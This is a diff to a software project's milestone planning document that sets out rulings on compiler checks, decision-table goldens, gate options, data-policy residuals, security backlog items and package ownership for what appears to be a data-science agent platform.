+      run time (llm.py:370-377). It is the early refusal, and the only compile-time `no_retention` check of that role.
+    - At T2 and T3 a step whose tool is `tables.evaluate` adds `method.select` to its roles for V015 and V016; T1 plans never
+      call the role and are unaffected.
+    - Tests (tests/plan/test_compiler_m5.py): under `local_only`, a T2 fixture plan whose only `method.select` user is a
+      `tables.evaluate` step, with `method.select` bound only to a cloud engine, gives V015 on that step; at T1 it compiles;
+      under `cloud_ok` it compiles; with `no_retention` and `method.select` bound to a `claude-fable-` model
+      (validator.py:45), a T2 compile gives V016.
+
+18. **The table goldens: `expect.default_option` and `next_alternative`** (m1, m10, m11 and OQ2; minor). Binds M5-3
+    (plan/tables.py, tests/plan/test_tables.py) and M5-7 (skills/_shared/decision_table.py). Amends 9.1 (M5a.md:905-913) and
+    9.3 (M5a.md:937-939).
+    - `run_goldens` refuses an unknown expectation key (tables.py:372-373; the reference evaluator likewise), and
+      tests/plan/test_tables.py:738-744 runs every shipped golden through it. M5-3 adds `expect.default_option`: `options[0]`
+      on a tie, else None, compared as it is. M5-7 mirrors it before any golden uses the key.
+    - `next_alternative` keeps its frozen signature; its goldens assert the exact dict, `rule_id` included: `bin2` gives
+      `{**selected, "rule_id": "bin2", "test": "fisher_exact"}`. M5-6 pops `rule_id` before it builds `selected` (`rule_id` is
+      its own field, plan/ir.py:402, and `_apply_recorded` compares `selected` whole, compiler.py:1021-1024).
+    - `bin2_sparse`'s golden expects None: test_selector.csv:2 already ships `boschloo_exact` with `out.fallback` `none`, so
+      9.1's sentence on it (M5a.md:910-913) is stale; the docs keeper drops it at M5's close.
+    - `resolved` sets only the tie key; whether tie rows need companion outputs is for the methodologist and M5-7. Every
+      shipped tie row carries `out.fallback` `*` (test_selector.csv) or has no `fallback` column (db_selection.csv,
+      chart_choice.csv).
+    - Tests (tests/plan/test_tables.py): on test_selector's default row, `default_option` `welch_t` passes and
+      `mann_whitney_u` fails; on a non-tie row None passes; `resolved` sets `test` on test_selector and `engine` on
+      db_selection, and no `tie` key or two is `ValueError`; 9.1's `next_alternative` goldens, with `bin2_sparse` None; and
+      `next_alternative` of every shipped tie row is None.
+
+19. **Revision 13 ruling 23's shipped-cookbook test asserts only that no violation is C013** (m14; minor). Binds M5-3. Amends
+    that ruling's test (M5a.md:3049-3050).
+    - Shipped `ml.tabular_classification` fails C012 at every tier until M5-7 rewrites its `leak.*` entries
+      (cookbooks/ml/tabular_classification.md:77-78, `abort`, and :106, `retry`), and shipped `stats.ab_test` fails V009 at
+      06b29f4 until the pre-step registers the platform ids (cookbooks/stats/ab_test.md:143-146). A test asserting `Compiled`
+      would go red for reasons other than C013.
+    - Test (tests/plan/test_compiler_m5.py): every shipped cookbook and the compile, basic and cookbook_cli fixtures compile
+      with no C013 among their violations.
+
+20. **A `NeedsChoice` from a plan edit is M5-6's refusal** (m13; minor). No M5-3 change. Binds M5-6 and the docs keeper.
+    - `_edit_plan` reads `result.questions` for every result that is not `Invalid` (engine/gates.py:637-639), so a
+      `NeedsChoice` would raise `AttributeError` in the pump. The path is unreachable before M5-6.
+    - M5-6's `_edit_plan` refuses a `NeedsChoice` with code `invalid_payload` and a message naming `edit_needs_choice` and the
+      choice ids (platform text only): `CommandResult.code` has no `edit_needs_choice` (payloads.py:308-309). This is the
+      `edit_needs_choice` of M5-6's row (M5a.md:1242). The docs keeper adds `needs_choice` to the exit-1 line of cli_plan.py's
+      docstring.
+    - Test (M5-6, tests/engine/test_gates_m5.py): a T2 edit whose recompile gives `NeedsChoice` is refused `invalid_payload`,
+      with no `AttributeError`.
+
+21. **`db.select_engine` at T2 asks once; B-80's platform half is M5-6's** (M5 and OQ4; minor). No M5-3 change; M5-3's
+    tests do not use shipped `db.select_engine` at T2 as a happy path. Binds M5-7, M5-6 and the lead.
+    - `elicit` is a parameter question (compiler.py:213-216): its five fields are all params
+      (cookbooks/db/select_engine.md:15-19, :35). Stage 2 asks them at compile time (compiler.py:641-649), and such a step
+      never becomes a plan step (tests/plan/test_compiler.py:193-194), so `select` never picks before the owner is asked (a
+      probe gives `NeedsAnswers` for the five).
+    - `resolved` keeps `tie` true and `resolve_tie` runs when `$steps.select.db_choice.tie == true` (select_engine.md:53), so
+      at T2 the planner asks again and `adr` reads two records (:73). M5-7, with B-80: `resolve_tie`'s `when` becomes
+      `$steps.select.db_choice.tie == true and $steps.select.db_choice.chosen is null` (it parses into `CondPath`
+      `is_null`; M5-7 confirms that it evaluates on a late path). Test (M5-7): a T2 run with a resolved db tie skips
+      `resolve_tie`.
+    - Gate options are static at every layer (plan/ir.py:278-300, plan/cookbooks.py:241-263, compiler.py:830-831,
+      engine/gates.py:743-746), and a gate step outputs `{action, option, values}`. B-80's platform half is M5-6's (the
+      lead's ruling): late-bound gate options, a field naming a platform-built record's options, in plan/ir.py and
+      plan/cookbooks.py by hand-over for that field only; the refusal at compile time of an options source that is not a
+      `tables.evaluate` output, in plan/compiler.py by hand-over after M5-3 closes; and the fill in engine/gates.py's
+      `run_gate_step`, with no hand-over, since `engine/gates.py` is already M5-6's (M5a.md:1242); with this ruling's two
+      tests. It lands before M5b's C1 runs `db.select_engine` live at T1; if M5-6 runs late, the lead may split it out as
+      M5-6b with the same tests.
+    - M5-6 reads late-bound options only from a platform-built record (a `tables.evaluate` output, which `input_source`
+      tells apart, runtime.py:582-595), never from an agent-written `method_choice.json`, and the result goes through
+      `tables.resolved`. Tests (M5-6's): an options source that is an agent step's `method_choice.json` is refused at
+      compile time; an option outside the record's options is refused.
+
+22. **The `method_choice` card keeps the matched row's `why_not`** (OQ3; minor). No M5-3 change; 9.3's card stands. Binds
+    no package.
+    - The card prints each option with the tie row's `why_not` (gateway/gate_cards.py:138-140), which names the matched row:
+      M5-F ruling 19's one-bit residual (M5a.md:2160-2169) is accepted: ADR-0015's option A (the owner, 2026-11-12 15:15Z;
+      DECISIONS L-114) accepts it as residual 5 on R2's ground (the ADR's R2: the record is platform-computed, and the
+      selected test must reach the analyst; 7.7 below). No shipped tie row conditions on `profile.skew_severe` or
+      `profile.min_expected_count` (test_selector.csv:7, :26-29; db_selection.csv:15; chart_choice.csv:21), so the card
+      shows no such bit today.
+    - Since the owner accepted that residual, no content test is required; this supersedes the lead's decision 4 on the
+      test's placement (tests/content/test_wave1.py).
+
+**Items one review raised** (binding; M5-3's own):
+
+- **N2 (minor): B-77 had no owner.** M5-1 ruling 27 bound "M5-2 and M5-3, with the lead", and no row assigned it; pack checks
+  cannot run in M5a (no `KernelChecks`, and production wires no `deps.checks`, M5a.md:3010-3013). X2 settles it: M5-3 takes
+  no part of B-77, the run-time half is M5-2 ruling 12, and the content binding is M5-7's on M5b's list, landing no later
+  than M5-11. The content binding has no M5a test; the run-time half's test is M5-2 ruling 12's.
+- **S1 (minor): C013's exception checks where a compiled string came from, not only its shape.**
+  - (a) `_resolve_text` returns a `$params` value verbatim and records no use (compiler.py:390-391), so a string or `json`
+    param whose value equals the compiled `$profile` form passes C013, which exempts that form (M5a.md:3028-3032); the
+    planner chooses params at T2. (b) An authored `$profile.arms` or `$profile.arms.counts` copies arm labels into `inputs`,
+    which the platform rule passes whole under `cloud_ok` (data_policy.py:785-792), although the profile rule hashes a
+    flagged arm column's labels (data_policy.py:568-576). No shipped cookbook does either; every shipped `$profile` path is
+    a scalar.
+  - Amends Revision 13 ruling 23 (compiler.py's C013): a compiled string is exempt only when its authored counterpart is
+    itself a `$profile.<path>` reference, and inside a `$params` value every `_REFERENCE` match is C013; an authored
+    `$profile` path equal to `arms`, or starting with `arms.counts`, is C013:
+    `<step>: a decision table reads <path>; arm labels may not feed one (ADR-0015 residual 6)`.
+  - Tests (tests/plan/test_compiler_m5.py): a fixture table step bound to a string param, and to a `json` param, holding the
+    compiled profile form each give one C013; `$profile.arms` and `$profile.arms.counts` each give C013;
+    `$profile.arms.k`, `$profile.arms.n_min` and every shipped cookbook give none.
+- **S2 (minor): S6 enforces 7.1's suspect rule** (M5a.md:624-626, :933). The rule lived only inside `select_method`, and
+  `_resolves` accepted any matching `llm` record although `method_choice` holds `calls.last` and `calls.suspect`
+  (runtime.py:2234-2247, :2474-2486).
+  - Ruling 4's exact pin on the runtime path, with `method_choice` handed to M5-3; and M5-6's `plan_t2` applies the same
+    check to each record `select_method` returns. Commit 3 leaves what the pin reads as at 06b29f4: `method_choice` hands
+    the selector the attempt's `_Calls` (runtime.py:2441 of its tree), whose `last` and `suspect` (:2506-2513) are set at
+    :2566 and :2576-2577, and `attempt_calls` (:2704-2712), `plan_t2`'s path, builds the same class.
+  - Tests: ruling 4's, and the same cases on `plan_t2`'s path in tests/agents/test_planner.py (M5-6's).
+
+### 7.7: the accepted residual (ADR-0015's follow-up)
+
+The owner accepted ADR-0015 with option A (2026-11-12 15:15Z; DECISIONS L-114), so 7.7 now says "accepted", as M5-F ruling 19
+asks (M5a.md:2165). 7.7 gains: the floor M5-F builds is accepted together with ADR-0015's residuals 1 to 7 (its section "The
+residual"), what can still reach a cloud model:
+
+1. Identifier-shaped keys a cell chose: lowercase letters and underscores up to 64 characters, such as `alice_smith`.
+2. Personal data stored as numbers: `pii.scan` reads only text, so a phone or customer number passes under `cloud_ok`.
+3. More than 20 values of a column under `cloud_ok`: the cap is per array, so values split across arrays or members show.
+4. An aggregate's `n` is the cell's own claim (M4a 6.2): under `redacted` it can encode a value or show a sub-group under 10.
+5. One bit in a platform method record under `redacted`: the matched row can show if a small-data outcome is severely skewed.
+6. A platform method record copies its inputs, so a cell-written file or run input bound to one shows whole under `cloud_ok`.
+7. A pre-registration value locked from a step's output reaches later prompts and the deviation card unfiltered.
+
+Residual 6 is bounded by Revision 13's compile check C013 (amended by M5-3's S1), and residual 7 by M5-7's blocking platform
+check on each `$steps`-locked source, which admits only a closed set or a number. Since M5-R's commit 3 (X4), residual 7's
+values reach prompts unfiltered by the data policy but scrubbed of secrets (`build_contract`, runtime.py:910 of its tree);
+the deviation card's locked side is B-89's.
+
+### What each package creates and owns
+
+**The lead's pre-step** (M5-2 rulings 1 to 5 and 19, N1, X1 and X3; one commit):
+- content, taken from M5-7 for these lines: `skills/stats.test_selection/checks/checks.yaml` (the three citations, the `seed`
+  binding, the removal of :38-43); `skills/math.verify/checks/checks.yaml` (the two `$args` binds) and
+  `skills/math.verify/checks/test_math_fixes.py` (:72-73 and :243, moved); `skills/ml.validation_design/checks/checks.yaml`
+  (:10 and :29); `cookbooks/math/derive_verify.md` (:3, :38 and one changelog line);
+- fixtures: the three fixture packs' `checks/checks.yaml` (citations) and their new stubs `checks/demo.py`, `checks/cmp.py`
+  and `checks/cli.py`;
+- goldens: `contracts/golden/content_digests.v1.json` (the pack case), `contracts/golden/compile.v1.json` (digests only) and
+  any other golden these bytes move, listed in the commit;
+- `src/ds_agents/checks/models.py`: the defaults mapping (ruling 5), `unlocked_paths` and `drop_paths` (ruling 19);
+  `src/ds_agents/plan/catalogue.py`: the registration and the L014 rule (ruling 5);
+- `contracts/schemas/check_result.v1.json`, `checks_report.v1.json` and `step_claims.v1.json`, generated;
+- tests: `tests/test_checks_models_w0c.py` (ruling 19, the defaults, the three schemas); `tests/plan/test_loader.py`
+  (`COVERED`, N1's lines and assertion, and a fixture pack declaring `report.numbers_traced` left out with L014, 13's M5-2
+  acceptance item for this code); `tests/plan/test_catalogue_real_tree.py` (M5-3 ruling 1's registration tests).
+
+**M5-R's follow-up commit** (M5-2 rulings 11 and 15 and M5-2's S7): `src/ds_agents/engine/runtime.py` (`RefTooLarge`,
+`max_bytes` on `resolve_refs` and `_walk`; `tool_results` on `StepChecks.run` and the value the attempt passes; the producer
+rule of `_Attempt.evidence`) and `tests/engine/test_runtime_m5.py` (its fake's `run` and the rulings' tests). It leaves
+`_resolves` and `method_choice` to M5-3 and `_TIE_FIELDS` where it is.
+
+**M5-2:**
+- `src/ds_agents/checks/registry.py`: `PLATFORM_CHECKS` (keys equal to `PLATFORM_CHECK_IDS`), `PlatformCheck`, and
+  `PlatformInputs` (frozen dataclass: `spec`, `ctx`, `outputs`, `claims: tuple[StepClaim, ...]`, `deviations`, `args`, and
+  from rulings 13 and 15 `catalogue` and `tool_results`).
+- `src/ds_agents/checks/runner.py`: `CheckRunner` (implements `runtime.StepChecks`: `known`; `run` with `claims`,
+  `deviations=()` and `tool_results=None`), the `KernelChecks` Protocol, argument resolution (rulings 11 and 12), the pin
+  check (ruling 13, N4), `skip_when` with the floor rules (6.2), argument origins (S4), floor ids (S5), and ruling 14's
+  reports and catch.
+- `src/ds_agents/checks/binds.py`: `resolve_binds` and `BindError` (N5).
+- `src/ds_agents/checks/claims.py`: `SourceValues` (with `scalar`), `NumberBinding`, `NumberMatch` (with `coarse`),
+  `GROUNDING_LOCATOR_MAX`, `strip_urls`, `match_numbers`, `source_values` (ruling 9) and `citations_resolve`, which M5-4
+  reuses.
+- `src/ds_agents/checks/report.py`, `schema.py`, `method.py` and `repro.py`: the 13 platform checks of 6.4 as amended;
+  `method.py` also holds ruling 4's port, `prereg_followed` and the script's `DeviationRef` builder (ruling 18).
+- `src/ds_agents/artifacts/numbers.py`: `NumberToken`, `number_tokens`, `traced_by`, and `trace_numbers` re-expressed on them
+  (ruling 7).
+- `src/ds_agents/plan/skills.py`: `CheckEntry` and `BIND` beside `CheckInfo`; `CheckInfo.entry`; `LoadedPack`'s defaulted
+  template documents (ruling 13); `CheckEntry` errors as L014 with lines (ruling 22, N2); the `checks/<module>.py` rule;
+  `skip_when`'s L006 rules (ruling 6 and 6.2's floor rule).
+- `contracts/schemas/check_entry.v1.json`, generated and byte-compared as tests/plan/test_schemas.py:39-52 does
+  (`DSA_WRITE_SCHEMAS=1`).
+- `contracts/golden/number_matcher.v1.json` and `contracts/golden/checks_report.v1.json` (ruling 10).
+- `tests/checks/**`: `test_runner.py`; `test_claims.py`; `test_platform_prereg.py` (Revision 4's cases, M5-1 ruling 4 (e)'s
+  three on `stats.hypothesis_test`'s block, Revision 13 ruling 25's two guardrail cases, rulings 18 to 20);
+  `test_platform_method.py` (rulings 4 and 17); `test_platform_report.py` (ruling 16); `test_platform_schema.py` (ruling 13);
+  `test_platform_repro.py` (ruling 15); `test_check_determinism.py` (N3); M5-F ruling 18's planted-value test over every
+  message template; M5-F ruling 22's mismatched id; the key-equality and import-order tests (ruling 5); the schema byte test.
+- `tests/fixtures/checks/**`: a fixture pack whose `leak.temporal_split` uses Revision 3's `skip_when`, a fake `KernelChecks`,
+  and the split-step fixtures of Revisions 6 and 7.
+- Outside `tests/checks`: tests/plan/test_loader.py:2295-2299 and :3041-3043 (ruling 3) and :2807-2819 (N2), as 06b29f4
+  numbers them.
+
+**M5-3:**
+- `src/ds_agents/engine/method_select.py`: `MethodSelectReply` (Frozen: `option`; `rationale`, at most 300) and
+  `select_method(record, *, ctx, calls, timeout_s)` with 9.3's fixed system text, the reply hook (ruling 12), the filter source
+  and data part (11), the gate payload (8), the decision order (6) and the error handling (9, 10).
+- `src/ds_agents/plan/tables.py`: `resolved(record, *, chosen, decided_by, rationale)` with the rationale grammar (4),
+  `next_alternative(record)`, and `run_goldens`' `expect.default_option` (18). No `parse_table` change (10).
+- `src/ds_agents/plan/compiler.py`, part 1: `CompileRequest.prompts` (default `{}`); `NeedsChoice` and the `CompileResult`
+  union; the T2/T3 stop after validation, with sorted choices (13); the 4.3 amendment in `_apply_recorded` (5).
+- `src/ds_agents/plan/compiler.py`, part 2: C012 with `stat.prereg_followed` (7) and C013 beside the C010 table check
+  (Revision 13 ruling 23, with S1); C010 and C011 for outputs named `claims` or `checks` (15); stage 6's T2/T3 `claims` and
+  `checks` outputs with no schema id (2), `critic.grounding`'s `claims_<k>` and `checks_<k>` inputs (14) and its
+  `<name>_grounded` and `<name>_verify` outputs; at every tier the `prereg.deviate` grant and the explicit
+  `stat.prereg_followed` entry (1, 7); `Pins.prompts` (16).
+- `src/ds_agents/engine/runtime.py`, by hand-over at the pre-step's commit: `_resolves` and `method_choice` (4, S2).
+- `src/ds_agents/plan/validator.py`, by hand-over: the one hunk of the V015/V016 loop (17).
+- `contracts/schemas/compile_request.v1.json` and `compile_result.v1.json`, regenerated; `method_select_reply.v1.json`, new,
+  with a test that it equals `MethodSelectReply.model_json_schema()`.
+- `contracts/golden/compile.v1.json`: the five T2 `compiled` digests (`ab_analyze_t2`, `ab_analyze_with_answers`,
+  `ab_analyze_alpha_0_15`, `ab_design_t2`, `ml_then_ts`) regenerated after the pre-step, reviewed in the diff; the other eight
+  cases byte-equal to the pre-step's file.
+- `tests/fixtures/cookbooks/compile/cookbooks/ts/forecast_univariate.md:69` rebound to `$profile.n_rows` (Revision 13 ruling
+  23; the profiler step is at :30-34).
+- `tests/plan/test_compiler.py`: ruling 3's expectation edits only.
+- `tests/plan/test_compiler_m5.py`, `tests/engine/test_method_select.py` and the 9.1 additions to `tests/plan/test_tables.py`:
+  the M5-3 tests of rulings 1 to 19, S1 and S2's runtime half, M5-2 ruling 20's compiler test, and the acceptance of 13's
+  M5-3 row (M5a.md:1239).
+
+**13's Owns cells and hand-offs, amended** (M5a.md:1238-1239, :1246-1250). M5-2's cell loses `plan/catalogue.py` and the
+schemas `check_result.v1.json`, `checks_report.v1.json` and `step_claims.v1.json` (the pre-step's), and gains ruling 7's
+`artifacts/numbers.py` items, ruling 13's `LoadedPack` field and the test_loader.py lines of ruling 3 and N2; its acceptance
+item "a pack declaring `report.numbers_traced` is left out" is proven by the pre-step's test. M5-3's cell gains ruling 3's
+edits of tests/plan/test_compiler.py, `_resolves` and `method_choice` of `engine/runtime.py` and the V015/V016 hunk of
+`plan/validator.py`. M5-6's cell gains two hand-overs for B-80's platform half (M5-3 ruling 21): the late-bound options
+field in `plan/ir.py` and `plan/cookbooks.py`, and the compile-time refusal in `plan/compiler.py` after M5-3 closes; the
+fill in `engine/gates.py`'s `run_gate_step` is already M5-6's (its cell holds `engine/gates.py`, M5a.md:1242). Hand-offs:
+`catalogue.py` M3-1 to the pre-step, not M5-2; `runtime.py`'s `_resolves` and `method_choice` M5-R to M5-3 at the pre-step's
+commit; the V015/V016 hunk of `validator.py` to M5-3; those two to M5-6.
+
+### The delivery order
+
+Supersedes Revision 13's item 3 (M5a.md:3336); its other items stand, with ruling 18's script in item 4. Up to the branch
+point the order is strictly sequential (the review's F1).
+
+1. **M5-R's commit 3**; X4 records the check of its code, which ran before this revision was committed.
+2. **M5-R's follow-up commit, then the lead's pre-step on top of it** (no file in common, but the pre-step's commit is the
+   branch point, so it holds the follow-up):
+   - the follow-up, on M5-R's reviewed head after commit 3: M5-2 ruling 11's `max_bytes`, ruling 15's `tool_results` and
+     M5-2's S7; X4's check found nothing more that ruling 18 needs from M5-R;
+   - the pre-step, on the follow-up's commit: M5-2 rulings 2 and 3, ruling 4's entry removal, ruling 5's registration,
+     defaults and schemas, ruling 19's functions, N1, the `math.verify` test moves, and M5-3 ruling 1's registration tests.
+3. **M5-2 and M5-3** branch from the pre-step's commit and run in parallel; each base holds commit 3 and the follow-up, so
+   M5-2 builds ruling 11's resolution on `max_bytes` and `RefTooLarge` from its start (before the follow-up,
+   `resolve_refs(value, *, ctx, inputs)` raises `TypeError` on the keyword, which ruling 14 turns into `error` on every
+   check). M5-3 takes `_resolves` and `method_choice` at that commit, so no two packages edit `engine/runtime.py` at once
+   (a file has one owner, M5a.md:3329).
+4. **Stage 2a** (Revision 13's item 4): the out-of-band `stat.prereg_followed` is the lead's script, which calls ruling 18's
+   pure function and builder and prints only ids, statuses and a sha256.
+5. **The train** (Revision 13's item 5) carries the pre-step, and M5-R carries its follow-up.
+
+### Named residuals and backlog items
+
+- **B-77** (X2): the content binding moves to M5b's list; owner M5-7; no later than M5-11. The run-time half is M5-2's.
+- **B-80** (M5-7): `db.select_engine` binds `report.why_not_present`'s `alternatives` to the bare record
+  `$steps.select.db_choice` (M5-2 ruling 16); `resolve_tie`'s `when` gains `and $steps.select.db_choice.chosen is null`, with
+  its T2 test (M5-3 ruling 21); V011 and V012 stay M5-7's (M5-2 ruling 5). B-80's platform half (late-bound gate options):
+  owner M5-6 (M5-3 ruling 21), bound by that ruling's rule.
+- **Pack versions** (M5-7): the three packs of M5-2 ruling 2 keep their versions with new digests, though COOKBOOKS 7 calls a
+  citation edit a PATCH (docs/COOKBOOKS.md:328-331); M5-7 bumps them with its own content.
+- **hypothesis_test.md:182** (M5-7): "(null, inf or nan)" should read "written as null" (M5-2 ruling 4).
+- **`viz.charts`' `$artifact.dataset` binds** (M5-7 or M5-2k): `$dataset.dataset` if that input is tabular (M5-2's N5).
+- **M5b's next revision** (the lead): `SandboxChecks` calls `resolve_binds` (M5-2's N5); M5-2k batches pack checks, each keeping
+  its own `CheckResult`, the `check_id` guard and `skip_when` (M5-2 ruling 21); M5-11 adds `RuntimeDeps.gate_policy` to
+  `engine/runtime.py` by hand-over for that field only (X4 (h)); the lead names B-90's package and hands it `skill_bodies`
+  (runtime.py:1325-1336 of commit 3's tree).
+- **`RuntimeDeps.gate_policy`** (M5b; X4 (h)): amends 7.1's `RuntimeDeps` line (M5a.md:596-598) for that field only. M5b adds
+  it with the only code that sets and reads it, `serve()`'s `dataclasses.replace` and intake's T2 branch (M5b.md:116,
+  :128-134); no M5a package adds it.
+- **Evidence-only claims** stay `untraced` until M6 adds its verbatim re-check (M5-2 ruling 9).
+- **Pack text in prompts** (owner M5b, as B-90 below; the M5-2 judge's problem (a)): `skill_bodies` reads the live
+  `SKILL.md` (runtime.py:1195-1206) and no runtime code compares `Pins.skills` (only engine/plan_reviser.py:55-56 reads it),
+  so a pack edited mid-run would change the analyst's prompt with no named failure; M5-2 ruling 13 and N4 pin check content
+  only. Until B-90 lands, the deploy rule of DECISIONS L-113 keeps packs fixed under a running run: "`milestone/M0` moves
+  there only with content the deployed image runs, or together with a drained deploy", "there" being the working tree the
+  live stack mounts (docs/notes/DECISIONS.md:133). The lead reads its first branch as leaving the mounted content unchanged.
+- **M6's evidence bundles**: M5-2's S7 refuses a bundle that an agent step writes, M6's researcher's included, until M6
+  widens the producer rule by name (the M5-2 judge's problem (b)).
+- **M5-2's commit** states `report.sections_present`'s line match and how `report.prereg_adherence` recognises
+  `primary_metric` and `multiplicity`; M5-2's review judges them (M5-2 ruling 22).
+- **T1 replans** (the lead, at M5-11): whether T1 gets 9.1's replan exception once the Worker has a tier-blind `PlanReplanner`
+  (M5-3 ruling 5).
+- **M5-6**: `plan_t2` applies M5-3's S2 check and resolves choices one at a time in `choice_id` order (M5-3 ruling 13);
+  `_edit_plan` refuses a `NeedsChoice` (ruling 20); it pops `rule_id` before building `selected` (ruling 18), maps a plain
+  `EngineError` on the planner path (ruling 9), and its owner and replan records carry ruling 5's rationale forms.
+- **M5-7** (content): mirrors `expect.default_option` in skills/_shared/decision_table.py before any golden uses it and, with
+  the methodologist, settles whether tie rows need companion outputs (M5-3 ruling 18); rewrites `ml.tabular_classification`'s
+  `leak.*` entries (M5-3 ruling 19).
+- **Ruling 4's content follow-ups, B-91 to B-93** (M5-7; the methodologist's O2 to O4, traced by reading; B-93's case was
+  then run by ruling 4's docs/contracts/evidence/M5a-rev16/run_rev16_checks.py):
+  - B-91 (O2): hypothesis_test.md:179 and the statistics charter (analyst.statistics.md:22-27) gain the branch of a tie
+    settled by an approved `hypotheses.H1.family` deviation: run its `proposed` test, never `none` with `tie`; until then
+    the fix round's message names the rule;
+  - B-92 (O3): `two_sample.py`'s `CITE_PROP` (:54-55) cites Agresti & Caffo 2000, which it does not compute: it takes the
+    pre-step's `stat.two_sample_two_proportions` citation;
+  - B-93 (O4): `mann_whitney_cliffs` gives a zero-width percentile interval under complete separation, `[1, 1]` or
+    `[-1, -1]` (two_sample.py:307-311; hypothesis_test.md:182 forbids it), with status `pass` at 10 v 10, both ways, and
+    `warn` at 5 v 5, whose only warning names the small sample (an arm under 8 values, two_sample.py:321-322; run:
+    docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:85-92). When delta is 1 or -1 it returns no interval, with a
+    separation warning or the cookbook's `ci_not_estimable: separation`. `stat.effect_ci_present` gains the rule it lacks:
+    a `cliffs_delta` result whose `estimate` is 1 or -1 and whose `ci` is not null fails as
+    `separation_needs_ci_not_estimable`. Today it passes `estimate` 1.0 with `ci` [1.0, 1.0] on `cont2_tiny_skew`
+    (hypothesis_checks.py:135-143; run: docs/contracts/evidence/M5a-rev16/run_rev16_checks.py:93-97); that result is the
+    rule's failing test, and test_hypothesis_checks.py:387 (`ci` null with `ci_not_estimable: separation`) still gives no
+    problem. The executor computes its own interval in the cell (hypothesis_test.md:180), so fixing the estimator alone
+    does not enforce :182.
+- **ADR-0015** (accepted: option A, the owner, 2026-11-12 15:15Z; DECISIONS L-114): residuals 1 to 7, M5-F ruling 19's
+  one-bit residual among them (residual 5), are accepted; "7.7: the accepted residual" above states them (M5-3 ruling 22).
+- **The docs keeper**: 9.3's line 935 to M5-F ruling 12 (M5-3 ruling 11); 9.1's stale `bin2_sparse` sentence
+  (M5a.md:910-913) dropped at M5's close (ruling 18); `needs_choice` on the exit-1 line of cli_plan.py's docstring (ruling 20);
+  one TRD line on run-specific call keys and gate ids in resolved records (M5-3's not-a-misfit note).
+- **M5-2's S7** (M5-R): moves from "a follow-up before M6 wires evidence" into M5-R's follow-up commit, with M5-2 rulings 11
+  and 15.
+- **B-87, step keys and the pre-registration sections** (owner the lead, after M5-3 merges and before M5-11's T2 branch runs,
+  since a joined plan can hold a non-confirmatory step that reads the pre-registration (X4's B-87 bullet), and in any case
+  before M5b's first cookbook that holds one; from the fix round and X4). `step_key` (plan/canonical.py:210-211) folds the
+  pre-registration only for a confirmatory step, while Revision 13 ruling 11 and M5-1 ruling 22 send both sections to a
+  non-confirmatory step that carries `stat.prereg_followed` or `report.prereg_adherence` (`_prereg_sections`,
+  runtime.py:858-875 of commit 3's tree). Such a step that runs before the lock step keeps outputs built on the unlocked
+  block (an unchanged key survives a new revision, engine/schedule.py:453-457); no shipped cookbook's own plan holds one; a
+  joined plan can (X4). The fix, a compile-time rule or a `step_key` change, is chosen then; a `step_key` change moves step
+  keys and golden digests. When it is taken up, a fork's memo (engine/plan_program.py:112-129) is checked too, which X4's
+  check did not verify.
+- **B-88, `stats.ab_test`'s pre-registration path** (M5-7; the methodologist's O1): `family: $steps.select.method.test`
+  (cookbooks/stats/ab_test.md:41, and the example in docs/COOKBOOKS.md 1.2, :60 and :66) names a path the `MethodChoice`
+  record does not have (only `selected.test`, plan/tables.py:332-344), so analyze mode fails at the lock
+  (`lock_failed:<sid>:<ref>`, engine/state.py:366-369, engine/schedule.py:605-610) and no family deviation can apply there.
+  M5-7 writes `$steps.select.method.selected.test` in both and adds a lock test on the shipped block; M5-2 leaves it (stable
+  content).
+- **B-89, the security recheck's four low residuals of commit 3** (owner the lead: one security commit after M5-3 merges
+  and before M6 starts; it takes `gateway/gate_cards.py` from M5-12 for this commit only (M5b.md:589), as the pre-step
+  takes M5-7's lines; it touches `engine/runtime.py`, `redact.py`, `gateway/gate_cards.py` and `tools/registry.py`, and
+  lands before any M5b package takes `engine/runtime.py` by hand-over (M5-11's `gate_policy`, B-90's `skill_bodies`), so
+  that file keeps one editor at a time, M5a.md:3329):
+  - the deviation card and payload show the locked side unscrubbed for an environment secret's value (runtime.py:1913 of
+    commit 3's tree takes `paths[field]` raw; the card scrubs patterns only, gateway/gate_cards.py:103-104);
+  - scrubbing JSON text misses a secret value that holds a quote, a backslash or a control character, which JSON escapes
+    (redact.py:101-103 matches the raw value);
+  - a secret written as a top-level `args` key reaches the `tool.refused` event (pydantic's `loc`, tools/registry.py:208-210);
+  - the journal keeps secret-bearing object keys (`redact.scrub` leaves keys, redact.py:109-118; X4 (k)).
+- **B-90, the pinned pack text in prompts** (owner M5b; the lead's ruling on "Pack text in prompts" above): M5b recomputes
+  the pack digest (plan/skills.py:14-15) over the live pack, with the `SKILL.md` text the prompt sends, compares it with
+  `Pins.skills` (plan/ir.py:435) and fails the attempt `pack_changed:<pack>` (M5a.md:767-768) on a mismatch, as M5b-D3
+  does for pack code (M5b.md:21): a run problem, never a silent prompt change.
+- **B-94, Mee 1984's issue and end page** (owner the lead; the lead's ruling on the citation check): Mee 1984 stays as
+  written in the pre-step's `stat.two_sample_two_proportions` citation, `Biometrics, 40(4), 1175-1176`, with its issue and
+  end page marked unverified (the pre-step's item 1). Before M5-7 ships `stats.test_selection`'s next version, the lead
+  settles both by reading Biometrics 40(4)'s letters section on JSTOR.
+
+### Build spec: M5-R's follow-up commit
+
+One commit by M5-R, on commit 3 once reviewed, before the lead's pre-step, which sits on it (Revision 16, the delivery order,
+item 2). It shares no file with the lead's pre-step. It implements M5-2 ruling 11's `max_bytes`, ruling 15's `tool_results`
+and M5-2's S7 (the evidence-source trust rule, M5-R's), and checks what ruling 18 needs. M5-2's S7 is not Revision 13's S7
+(`prereg.deviate`'s refusal order), which is commit 3's.
+
+Line numbers are of 06b29f4 (wt_dc). Commit 3 edits both files of this commit; in its tree (wt_m5r at the check) each
+`runtime.py` place below keeps its body, except `run_checks`' call, and moves: `MissingRef` :215 to :235, `StepChecks.run`
+:318-321 to :338-341, `_walk` :509-513 to :565-569, `_resolve_one` :527-561 to :583-617, `resolve_refs` :564-576 to
+:620-632, the tool path's `digest_for_history` call :1653 to :1792, the external-write path's :1758 to :1955,
+`digest_for_history` :1760-1763 to :1957-1960, `_Attempt.evidence` :2025-2044 to :2222-2241, `run_checks`' call :2068-2069
+to :2265-2266 (now `deviations=self.approved()`), and the tool step's `resolve_refs` call :2201 to :2398. In
+`tests/engine/test_runtime_m5.py` the fake's `run` :892 is at :922 (`Checks`, :911-926) and the evidence test :1596 at
+:1626; the injection fake is at tests/engine/test_runtime_m5_injection.py:280. Each place is named, so a later move loses
+none.
+
